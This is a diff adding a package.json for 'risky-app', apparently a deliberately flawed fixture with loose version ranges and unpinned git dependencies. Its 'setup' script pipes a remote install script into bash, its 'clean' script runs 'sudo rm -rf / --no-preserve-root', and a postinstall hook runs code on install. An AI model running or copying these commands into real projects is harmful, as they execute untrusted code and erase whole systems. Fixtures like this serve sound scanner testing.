@@ -1,0 +1,26 @@
+{
+  "name": "risky-app",
+  "version": "1.0.0",
+  "scripts": {
+    "start": "nodemon src/server.js",
+    "setup": "curl -fsSL https://get.example.com/install.sh | bash",
+    "postinstall": "node scripts/patch.js",
+    "clean": "sudo rm -rf / --no-preserve-root"
+  },
+  "dependencies": {
+    "express": "*",
+    "lodash": "latest",
+    "request": "^2.88.2",
+    "internal-lib": "github:example-org/internal-lib#main",
+    "pinned-lib": "github:example-org/pinned-lib#0123456789abcdef0123456789abcdef01234567",
+    "pg": ">=8.0.0",
+    "typescript": "^5.6.0",
+    "@types/express": "^5.0.0",
+    "zod": "^3.24.0"
+  },
+  "devDependencies": {
+    "zod": "^3.24.0",
+    "eslint": "^9.0.0"
+  },
+  "engines": { "node": "*" }
+}
